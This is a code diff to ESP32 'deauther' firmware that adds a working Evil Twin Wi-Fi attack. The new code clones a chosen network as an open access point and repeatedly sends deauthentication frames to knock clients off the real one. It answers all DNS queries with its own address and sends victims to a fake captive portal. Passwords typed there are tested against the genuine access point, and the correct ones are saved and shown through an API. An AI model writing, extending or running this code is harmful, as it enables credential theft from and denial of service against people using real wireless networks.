@@ -51,6 +51,7 @@ extern const char login_html_start[] asm("_binary_login_html_start");
 extern const char admin_html_start[] asm("_binary_admin_html_start");
 extern const char tools_html_start[] asm("_binary_tools_html_start");
 extern const char cyber_html_start[] asm("_binary_cyber_html_start");
+extern const char et_html_start[] asm("_binary_et_html_start");
 
 #define FW_VERSION "3.0.0-deauther"
 
@@ -58,6 +59,31 @@ static esp_netif_t *s_ap_netif = NULL;
 static esp_netif_t *s_sta_netif = NULL;
 static bool s_sta_connected = false;
 static char s_sta_ip[16] = "0.0.0.0";
+
+/* ================= Evil Twin (verified) state ================= */
+#define ET_MAX_CAPTURED 8
+typedef struct { char pass[65]; int64_t t; } et_cap_t;
+static volatile bool s_et_active = false;
+static char s_et_ssid[33];
+static uint8_t s_et_bssid[6];
+static uint8_t s_et_channel = 1;
+static volatile int s_et_verify_state = 0;
+static char s_et_verify_pass[65];
+static char s_et_verify_msg[96];
+static volatile bool s_et_deauth_pause = false;
+static volatile int s_et_deauth_sent = 0;
+static volatile int s_et_clients = 0;
+static volatile int s_et_last_reason = 0;
+static volatile int s_et_discon_events = 0;
+static et_cap_t s_et_caps[ET_MAX_CAPTURED];
+static volatile int s_et_cap_count = 0;
+static char s_et_portal_url[64];
+static char s_et_dns_ip[16];
+static volatile bool s_et_dns_run = false;
+static wifi_config_t s_et_saved_ap;
+static bool s_et_have_saved = false;
+static uint8_t s_et_saved_chan = 0;
+
 static int64_t s_boot_time_us = 0;
 static char s_session_token[40] = "";
 static uint32_t s_subnet_base = 0, s_subnet_mask = 0;
@@ -1541,6 +1567,7 @@ static void sta_slot_key(char *out, int slot, bool pass) {
 
 /* Heap buffers (static nahi): event task aur doosre tasks dono se bila-khatra chalta hai. */
 static bool sta_apply_network(int slot) {
+    if (s_et_active) return false;
     if (slot < 0 || slot >= STA_SLOTS) return false;
     char *ssid = malloc(33);
     char *pass = malloc(65);
@@ -1594,6 +1621,7 @@ static bool up_scan_slots(bool vis[STA_SLOTS], bool cfg[STA_SLOTS], bool do_scan
 /* Disconnect par STA_FAILOVER_FAILS baar fail hone ke baad chalta hai: scan karke sab se upar wala nazar aane wala saved network chunta hai.
  * Scan na ho sake (ya hidden SSID) to agla bhara hua slot (rotation) - purane failover jaisa. Task khud reconnect karta hai. */
 static void upstream_pick_task(void *arg) {
+    if (s_et_active) { s_up_scan_busy = false; vTaskDelete(NULL); return; }
     bool vis[STA_SLOTS], cfg[STA_SLOTS];
     int ncfg = 0, pick = -1;
     bool scanned = false;
@@ -1658,6 +1686,12 @@ static void wifi_event_handler(void *arg, esp_event_base_t base, int32_t id, voi
         }
         case WIFI_EVENT_STA_DISCONNECTED: {
             wifi_event_sta_disconnected_t *dc = (wifi_event_sta_disconnected_t *)data;
+            if (s_et_active) {
+                s_sta_connected = false;
+                strcpy(s_sta_ip, "0.0.0.0");
+                if (dc) { s_et_last_reason = dc->reason; s_et_discon_events++; }
+                break;
+            }
             s_sta_connected = false;
             strcpy(s_sta_ip, "0.0.0.0");
             int idx = s_discon_head;
@@ -1680,12 +1714,18 @@ static void wifi_event_handler(void *arg, esp_event_base_t base, int32_t id, voi
         case WIFI_EVENT_AP_STADISCONNECTED: {
             wifi_event_ap_stadisconnected_t *hdc = (wifi_event_ap_stadisconnected_t *)data;
             hist_on_disconnect(hdc->mac);
+            if (s_et_active && s_et_clients > 0) s_et_clients--;
             break;
         }
         case WIFI_EVENT_AP_STACONNECTED: {
             wifi_event_ap_staconnected_t *ev = (wifi_event_ap_staconnected_t *)data;
             seen_touch(ev->mac);
             hist_on_connect(ev->mac);
+            if (s_et_active) {
+                ESP_LOGI(TAG, "ET victim connected");
+                s_et_clients++;
+                break;
+            }
             char mac[18];
             snprintf(mac, sizeof(mac), "%02X:%02X:%02X:%02X:%02X:%02X",
                      ev->mac[0], ev->mac[1], ev->mac[2], ev->mac[3], ev->mac[4], ev->mac[5]);
@@ -3605,6 +3645,7 @@ static bool cyber_session_ok(httpd_req_t *req) {
 
 static esp_err_t cyber_scan_start_handler(httpd_req_t *req) {
     if (!cyber_session_ok(req)) return require_session_api(req);
+    if (s_et_active) return send_result(req, false, "Evil Twin active - stop it first");
     if (s_scan_state != 1) {
         s_scan_state = 1;
         if (xTaskCreate(scan_task, "scan", 4096, NULL, 4, NULL) != pdPASS) s_scan_state = 2;
@@ -3804,6 +3845,7 @@ static void deauth_aggr_task(void *arg) {
 
 static esp_err_t cyber_deauth_start_handler(httpd_req_t *req) {
     if (!cyber_session_ok(req)) return require_session_api(req);
+    if (s_et_active) return send_result(req, false, "Evil Twin active - stop it first");
     char buf[512]; read_body(req, buf, sizeof(buf));
     cJSON *j = cJSON_Parse(buf);
     if (!j) return send_result(req, false, "bad json");
@@ -3981,6 +4023,7 @@ static void beacon_task(void *arg) {
 
 static esp_err_t cyber_beacon_start_handler(httpd_req_t *req) {
     if (!cyber_session_ok(req)) return require_session_api(req);
+    if (s_et_active) return send_result(req, false, "Evil Twin active - stop it first");
     char buf[512];
     read_body(req, buf, sizeof(buf));
     cJSON *j = cJSON_Parse(buf);
@@ -4041,6 +4084,365 @@ static esp_err_t cyber_beacon_status_handler(httpd_req_t *req) {
         cJSON_AddStringToObject(r, "ssids", list);
     }
     return send_json(req, r);
+}
+
+/* ================= Evil Twin (verified) functions ================= */
+static void et_add_captured(const char *pass) {
+    if (!pass || !pass[0]) return;
+    for (int i = 0; i < s_et_cap_count; i++) {
+        if (strcmp(s_et_caps[i].pass, pass) == 0) { s_et_caps[i].t = esp_timer_get_time(); return; }
+    }
+    if (s_et_cap_count < ET_MAX_CAPTURED) {
+        snprintf(s_et_caps[s_et_cap_count].pass, sizeof(s_et_caps[s_et_cap_count].pass), "%.64s", pass);
+        s_et_caps[s_et_cap_count].t = esp_timer_get_time();
+        s_et_cap_count++;
+    } else {
+        int oldest = 0;
+        for (int i = 1; i < s_et_cap_count; i++) if (s_et_caps[i].t < s_et_caps[oldest].t) oldest = i;
+        snprintf(s_et_caps[oldest].pass, sizeof(s_et_caps[oldest].pass), "%.64s", pass);
+        s_et_caps[oldest].t = esp_timer_get_time();
+    }
+}
+
+static void et_set_ap_dns(const char *ip) {
+    if (!s_ap_netif) return;
+    esp_netif_dns_info_t dnsinfo;
+    memset(&dnsinfo, 0, sizeof(dnsinfo));
+    dnsinfo.ip.type = ESP_IPADDR_TYPE_V4;
+    esp_netif_str_to_ip4(ip, &dnsinfo.ip.u_addr.ip4);
+    esp_netif_dhcps_stop(s_ap_netif);
+    esp_netif_dhcps_option(s_ap_netif, ESP_NETIF_OP_SET, ESP_NETIF_DOMAIN_NAME_SERVER, &dnsinfo, sizeof(dnsinfo));
+    esp_netif_set_dns_info(s_ap_netif, ESP_NETIF_DNS_MAIN, &dnsinfo);
+    esp_netif_dhcps_start(s_ap_netif);
+}
+
+static void et_dns_task(void *arg) {
+    (void)arg;
+    int sock = socket(AF_INET, SOCK_DGRAM, IPPROTO_UDP);
+    if (sock < 0) { s_et_dns_run = false; vTaskDelete(NULL); return; }
+    struct sockaddr_in addr;
+    memset(&addr, 0, sizeof(addr));
+    addr.sin_family = AF_INET;
+    addr.sin_port = htons(53);
+    addr.sin_addr.s_addr = htonl(INADDR_ANY);
+    if (bind(sock, (struct sockaddr *)&addr, sizeof(addr)) < 0) {
+        close(sock);
+        s_et_dns_run = false;
+        vTaskDelete(NULL);
+        return;
+    }
+    ip4_addr_t tmp;
+    ip4addr_aton(s_et_dns_ip, &tmp);
+    uint32_t answer_ip = tmp.addr;
+    uint8_t buf[512];
+    uint8_t resp[512];
+    while (s_et_dns_run && s_et_active) {
+        struct pollfd pfd;
+        pfd.fd = sock;
+        pfd.events = POLLIN;
+        pfd.revents = 0;
+        if (poll(&pfd, 1, 500) <= 0) continue;
+        struct sockaddr_in from;
+        socklen_t flen = sizeof(from);
+        int n = recvfrom(sock, buf, sizeof(buf), 0, (struct sockaddr *)&from, &flen);
+        if (n < 17) continue;
+        if (buf[2] & 0x80) continue;
+        int qend = 12;
+        while (qend < n && buf[qend] != 0) {
+            if ((buf[qend] & 0xC0) == 0xC0) { qend += 2; break; }
+            qend += buf[qend] + 1;
+        }
+        if (qend >= n - 4) continue;
+        qend++;
+        uint16_t qtype = (uint16_t)((buf[qend] << 8) | buf[qend + 1]);
+        int qsec_len = (qend + 4) - 12;
+        int rl = 12 + qsec_len;
+        if (rl + 16 > (int)sizeof(resp)) continue;
+        memcpy(resp, buf, 12);
+        resp[2] = 0x81; resp[3] = 0x80;
+        resp[4] = 0; resp[5] = 1;
+        int an = (qtype == 1 || qtype == 255) ? 1 : 0;
+        resp[6] = 0; resp[7] = (uint8_t)an;
+        resp[8] = 0; resp[9] = 0; resp[10] = 0; resp[11] = 0;
+        memcpy(resp + 12, buf + 12, (size_t)qsec_len);
+        if (an) {
+            resp[rl++] = 0xC0; resp[rl++] = 0x0C;
+            resp[rl++] = 0; resp[rl++] = 1;
+            resp[rl++] = 0; resp[rl++] = 1;
+            resp[rl++] = 0; resp[rl++] = 0; resp[rl++] = 0; resp[rl++] = 60;
+            resp[rl++] = 0; resp[rl++] = 4;
+            memcpy(resp + rl, &answer_ip, 4); rl += 4;
+        }
+        sendto(sock, resp, (size_t)rl, 0, (struct sockaddr *)&from, flen);
+    }
+    close(sock);
+    s_et_dns_run = false;
+    vTaskDelete(NULL);
+}
+
+static void et_verify_task(void *arg) {
+    (void)arg;
+    s_et_deauth_pause = true;
+    esp_wifi_disconnect();
+    vTaskDelay(pdMS_TO_TICKS(400));
+    wifi_config_t cfg;
+    memset(&cfg, 0, sizeof(cfg));
+    int slen = (int)strlen(s_et_ssid); if (slen > 32) slen = 32;
+    memcpy(cfg.sta.ssid, s_et_ssid, (size_t)slen);
+    int plen = (int)strlen(s_et_verify_pass); if (plen > 64) plen = 64;
+    memcpy(cfg.sta.password, s_et_verify_pass, (size_t)plen);
+    cfg.sta.channel = s_et_channel;
+    cfg.sta.bssid_set = 1;
+    memcpy(cfg.sta.bssid, s_et_bssid, 6);
+    cfg.sta.scan_method = WIFI_FAST_SCAN;
+    cfg.sta.threshold.authmode = WIFI_AUTH_OPEN;
+    cfg.sta.pmf_cfg.capable = true;
+    cfg.sta.pmf_cfg.required = false;
+    s_et_discon_events = 0;
+    s_et_last_reason = 0;
+    esp_wifi_set_config(WIFI_IF_STA, &cfg);
+    esp_wifi_connect();
+    int waited = 0;
+    while (s_et_verify_state == 1 && waited < 15000 && s_et_active) {
+        if (s_sta_connected) break;
+        if (s_et_discon_events > 0) {
+            int r = s_et_last_reason;
+            if (r == 3 || r == 8) { s_et_discon_events = 0; }
+            else break;
+        }
+        vTaskDelay(pdMS_TO_TICKS(200));
+        waited += 200;
+    }
+    if (s_et_verify_state == 1) {
+        if (s_sta_connected) {
+            s_et_verify_state = 2;
+            snprintf(s_et_verify_msg, sizeof(s_et_verify_msg), "Correct password");
+            et_add_captured(s_et_verify_pass);
+        } else {
+            int r = s_et_last_reason;
+            if (r == 201 || r == 210 || r == 211 || r == 212) {
+                s_et_verify_state = 4;
+                snprintf(s_et_verify_msg, sizeof(s_et_verify_msg), "AP not found on channel %d", s_et_channel);
+            } else if (waited >= 15000) {
+                s_et_verify_state = 4;
+                snprintf(s_et_verify_msg, sizeof(s_et_verify_msg), "Timeout - AP not reachable");
+            } else {
+                s_et_verify_state = 3;
+                snprintf(s_et_verify_msg, sizeof(s_et_verify_msg), "Wrong password (reason %d)", r);
+            }
+        }
+    }
+    if (s_sta_connected) {
+        esp_wifi_disconnect();
+        vTaskDelay(pdMS_TO_TICKS(300));
+    }
+    s_et_deauth_pause = false;
+    vTaskDelete(NULL);
+}
+
+static void et_deauth_task(void *arg) {
+    (void)arg;
+    uint8_t frame[26];
+    static const uint8_t bcast[6] = {0xff, 0xff, 0xff, 0xff, 0xff, 0xff};
+    while (s_et_active) {
+        if (!s_et_deauth_pause) {
+            deauth_frame_build(frame, s_et_bssid, bcast);
+            esp_err_t e = esp_wifi_80211_tx(WIFI_IF_AP, frame, 26, true);
+            if (e == ESP_OK) s_et_deauth_sent++;
+        }
+        vTaskDelay(pdMS_TO_TICKS(300));
+    }
+    vTaskDelete(NULL);
+}
+
+static esp_err_t cyber_et_start_handler(httpd_req_t *req) {
+    if (!cyber_session_ok(req)) return require_session_api(req);
+    char buf[256];
+    read_body(req, buf, sizeof(buf));
+    cJSON *j = cJSON_Parse(buf);
+    if (!j) return send_result(req, false, "bad json");
+    cJSON *ssid = cJSON_GetObjectItem(j, "ssid");
+    cJSON *bssid = cJSON_GetObjectItem(j, "bssid");
+    cJSON *ch = cJSON_GetObjectItem(j, "channel");
+    if (!cJSON_IsString(ssid) || !ssid->valuestring[0] || strlen(ssid->valuestring) > 32) {
+        cJSON_Delete(j); return send_result(req, false, "ssid required (hidden SSID not supported)");
+    }
+    if (!cJSON_IsString(bssid) || strlen(bssid->valuestring) < 17) {
+        cJSON_Delete(j); return send_result(req, false, "bssid required");
+    }
+    unsigned int b[6];
+    if (sscanf(bssid->valuestring, "%x:%x:%x:%x:%x:%x", &b[0], &b[1], &b[2], &b[3], &b[4], &b[5]) != 6) {
+        cJSON_Delete(j); return send_result(req, false, "bad bssid");
+    }
+    int channel = cJSON_IsNumber(ch) ? ch->valueint : 1;
+    if (channel < 1 || channel > 14) channel = 1;
+    if (s_et_active) { cJSON_Delete(j); return send_result(req, false, "Evil Twin already active"); }
+
+    s_beacon_on = false;
+    s_deauth_attack_on = false;
+    for (int i = 0; i < DEAUTH_MAX_TARGETS; i++) s_deauth_targets[i].active = false;
+    vTaskDelay(pdMS_TO_TICKS(300));
+
+    snprintf(s_et_ssid, sizeof(s_et_ssid), "%.32s", ssid->valuestring);
+    for (int i = 0; i < 6; i++) s_et_bssid[i] = (uint8_t)b[i];
+    s_et_channel = (uint8_t)channel;
+    cJSON_Delete(j);
+
+    s_et_verify_state = 0;
+    s_et_verify_pass[0] = 0;
+    snprintf(s_et_verify_msg, sizeof(s_et_verify_msg), "Waiting for victim password...");
+    s_et_cap_count = 0;
+    s_et_clients = 0;
+    s_et_deauth_sent = 0;
+    s_et_deauth_pause = false;
+    s_et_discon_events = 0;
+    s_et_last_reason = 0;
+
+    char ap_ip[16];
+    get_setting("ap_ip", ap_ip, sizeof(ap_ip));
+    snprintf(s_et_portal_url, sizeof(s_et_portal_url), "http://%s/et/portal", ap_ip);
+    snprintf(s_et_dns_ip, sizeof(s_et_dns_ip), "%.15s", ap_ip);
+
+    if (esp_wifi_get_config(WIFI_IF_AP, &s_et_saved_ap) == ESP_OK) s_et_have_saved = true;
+    uint8_t cur_ch = 0;
+    wifi_second_chan_t sc;
+    esp_wifi_get_channel(&cur_ch, &sc);
+    s_et_saved_chan = cur_ch;
+
+    s_et_active = true;
+    esp_wifi_disconnect();
+    for (int i = 0; i < 10 && s_sta_connected; i++) vTaskDelay(pdMS_TO_TICKS(100));
+    esp_wifi_set_channel(s_et_channel, WIFI_SECOND_CHAN_NONE);
+
+    wifi_config_t apcfg;
+    memset(&apcfg, 0, sizeof(apcfg));
+    int sl = (int)strlen(s_et_ssid); if (sl > 32) sl = 32;
+    memcpy(apcfg.ap.ssid, s_et_ssid, (size_t)sl);
+    apcfg.ap.ssid_len = (uint8_t)sl;
+    apcfg.ap.channel = s_et_channel;
+    apcfg.ap.authmode = WIFI_AUTH_OPEN;
+    apcfg.ap.ssid_hidden = 0;
+    apcfg.ap.max_connection = 8;
+    apcfg.ap.beacon_interval = 100;
+    esp_wifi_set_config(WIFI_IF_AP, &apcfg);
+
+    wifi_config_t empty;
+    memset(&empty, 0, sizeof(empty));
+    esp_wifi_set_config(WIFI_IF_STA, &empty);
+
+    et_set_ap_dns(ap_ip);
+    vTaskDelay(pdMS_TO_TICKS(200));
+
+    s_et_dns_run = true;
+    xTaskCreate(et_dns_task, "et_dns", 4096, NULL, 3, NULL);
+    xTaskCreate(et_deauth_task, "et_deauth", 3072, NULL, 4, NULL);
+    ESP_LOGI(TAG, "Evil Twin started: SSID=%s ch=%d", s_et_ssid, s_et_channel);
+    return send_result(req, true, NULL);
+}
+
+static esp_err_t cyber_et_stop_handler(httpd_req_t *req) {
+    if (!cyber_session_ok(req)) return require_session_api(req);
+    if (!s_et_active) return send_result(req, true, NULL);
+    s_et_active = false;
+    s_et_dns_run = false;
+    s_et_verify_state = 0;
+    vTaskDelay(pdMS_TO_TICKS(700));
+    if (s_sta_connected) { esp_wifi_disconnect(); vTaskDelay(pdMS_TO_TICKS(200)); }
+    if (s_et_have_saved) {
+        if (s_et_saved_chan) esp_wifi_set_channel(s_et_saved_chan, WIFI_SECOND_CHAN_NONE);
+        esp_wifi_set_config(WIFI_IF_AP, &s_et_saved_ap);
+        s_et_have_saved = false;
+    }
+    char dns1[16];
+    get_setting("dns1", dns1, sizeof(dns1));
+    if (!dns1[0]) snprintf(dns1, sizeof(dns1), "8.8.8.8");
+    et_set_ap_dns(dns1);
+    sta_apply_network(s_cur_slot);
+    esp_wifi_connect();
+    ESP_LOGI(TAG, "Evil Twin stopped, restoring repeater");
+    return send_result(req, true, NULL);
+}
+
+static esp_err_t cyber_et_status_handler(httpd_req_t *req) {
+    if (!cyber_session_ok(req)) return require_session_api(req);
+    cJSON *r = cJSON_CreateObject();
+    cJSON_AddBoolToObject(r, "running", s_et_active);
+    cJSON_AddStringToObject(r, "ssid", s_et_ssid);
+    cJSON_AddNumberToObject(r, "channel", s_et_channel);
+    cJSON_AddNumberToObject(r, "clients", s_et_clients);
+    cJSON_AddNumberToObject(r, "verify_state", s_et_verify_state);
+    cJSON_AddStringToObject(r, "verify_msg", s_et_verify_msg);
+    cJSON_AddNumberToObject(r, "deauth_sent", s_et_deauth_sent);
+    cJSON *caps = cJSON_CreateArray();
+    for (int i = 0; i < s_et_cap_count; i++) {
+        cJSON *o = cJSON_CreateObject();
+        cJSON_AddStringToObject(o, "pass", s_et_caps[i].pass);
+        cJSON_AddNumberToObject(o, "ago_s", (int)((esp_timer_get_time() - s_et_caps[i].t) / 1000000));
+        cJSON_AddItemToArray(caps, o);
+    }
+    cJSON_AddItemToObject(r, "captured", caps);
+    return send_json(req, r);
+}
+
+static esp_err_t et_catchall_get_handler(httpd_req_t *req) {
+    if (!s_et_active) {
+        httpd_resp_set_status(req, "404 Not Found");
+        httpd_resp_set_type(req, "text/plain");
+        httpd_resp_sendstr(req, "Not found");
+        return ESP_OK;
+    }
+    const char *uri = req->uri;
+    if (strncmp(uri, "/et/portal", 10) == 0) {
+        httpd_resp_set_type(req, "text/html");
+        httpd_resp_send(req, et_html_start, HTTPD_RESP_USE_STRLEN);
+        return ESP_OK;
+    }
+    if (strncmp(uri, "/et/status", 10) == 0) {
+        cJSON *r = cJSON_CreateObject();
+        cJSON_AddNumberToObject(r, "state", s_et_verify_state);
+        cJSON_AddStringToObject(r, "msg", s_et_verify_msg);
+        cJSON_AddStringToObject(r, "ssid", s_et_ssid);
+        return send_json(req, r);
+    }
+    httpd_resp_set_status(req, "302 Found");
+    httpd_resp_set_hdr(req, "Location", s_et_portal_url);
+    httpd_resp_set_hdr(req, "Cache-Control", "no-store");
+    httpd_resp_send(req, "", 0);
+    return ESP_OK;
+}
+
+static esp_err_t et_catchall_post_handler(httpd_req_t *req) {
+    if (!s_et_active || strncmp(req->uri, "/et/submit", 10) != 0) {
+        httpd_resp_set_status(req, "404 Not Found");
+        httpd_resp_set_type(req, "text/plain");
+        httpd_resp_sendstr(req, "Not found");
+        return ESP_OK;
+    }
+    if (s_et_verify_state == 1) {
+        httpd_resp_set_status(req, "409 Conflict");
+        httpd_resp_set_type(req, "application/json");
+        httpd_resp_sendstr(req, "{\"ok\":false,\"error\":\"verifying\"}");
+        return ESP_OK;
+    }
+    char buf[160];
+    read_body(req, buf, sizeof(buf));
+    cJSON *j = cJSON_Parse(buf);
+    if (!j) return send_result(req, false, "bad json");
+    cJSON *pw = cJSON_GetObjectItem(j, "password");
+    if (!cJSON_IsString(pw) || !pw->valuestring[0]) {
+        cJSON_Delete(j);
+        return send_result(req, false, "password required");
+    }
+    snprintf(s_et_verify_pass, sizeof(s_et_verify_pass), "%.64s", pw->valuestring);
+    cJSON_Delete(j);
+    s_et_verify_state = 1;
+    snprintf(s_et_verify_msg, sizeof(s_et_verify_msg), "Verifying...");
+    if (xTaskCreate(et_verify_task, "et_verify", 4096, NULL, 5, NULL) != pdPASS) {
+        s_et_verify_state = 3;
+        snprintf(s_et_verify_msg, sizeof(s_et_verify_msg), "Task create failed");
+        return send_result(req, false, "task failed");
+    }
+    return send_result(req, true, NULL);
 }
 
 
@@ -4819,6 +5221,11 @@ static void start_webserver(void) {
         {.uri = "/api/speedhistory",   .method = HTTP_GET,  .handler = speedhistory_get_handler},
         {.uri = "/api/update/start",   .method = HTTP_POST, .handler = update_start_post_handler},
         {.uri = "/api/update",         .method = HTTP_GET,  .handler = update_get_handler},
+        {.uri = "/api/cyber/et/start", .method = HTTP_POST, .handler = cyber_et_start_handler},
+        {.uri = "/api/cyber/et/stop",  .method = HTTP_POST, .handler = cyber_et_stop_handler},
+        {.uri = "/api/cyber/et/status",.method = HTTP_GET,  .handler = cyber_et_status_handler},
+        {.uri = "/*",                  .method = HTTP_GET,  .handler = et_catchall_get_handler},
+        {.uri = "/*",                  .method = HTTP_POST, .handler = et_catchall_post_handler},
     };
     for (size_t i = 0; i < sizeof(uris) / sizeof(uris[0]); i++) {
         httpd_register_uri_handler(server, &uris[i]);
